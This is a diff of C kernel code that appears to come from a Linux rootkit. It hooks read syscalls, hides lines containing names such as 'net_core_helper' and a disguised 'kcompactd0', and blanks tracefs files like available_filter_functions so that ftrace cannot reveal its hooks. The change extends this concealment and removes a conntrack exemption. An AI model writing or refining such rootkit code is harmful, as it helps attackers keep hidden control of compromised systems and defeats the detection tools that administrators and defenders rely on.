@@ -538,10 +538,7 @@ static notrace bool is_nf_conntrack_file(struct file *file)
     
     if (!file || !file->f_path.dentry)
         return false;
-    
-    if (strncmp(current->comm, "conntrack", 9) == 0)
-        return false;
-    
+
     dentry = file->f_path.dentry;
     name = dentry->d_name.name;
     
@@ -1000,8 +997,8 @@ notrace static bool line_contains_sensitive_info(const char *line)
             if (strncmp(p, "net_core_helper", 15) == 0) return true;
             break;
 
-        case 'z':
-            if (strncmp(p, "zer0t", 5) == 0) return true;
+        case 'k':
+            if (strncmp(p, "kcompactd0", 10) == 0) return true;
             break;
 
         case 'o':
@@ -1349,7 +1346,10 @@ static notrace asmlinkage ssize_t hook_read_ia32(const struct pt_regs *regs) {
         return orig_read_ia32(regs);
 
     if (should_blank_tracefs()) {
-        if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
+        if (is_enabled_functions_file(file) ||
+            is_touched_functions_file(file) ||
+            is_tracefs_list_file(file, "available_filter_functions") ||
+            is_tracefs_list_file(file, "available_filter_functions_addrs")) {
             fput(file);
             return 0;
         }
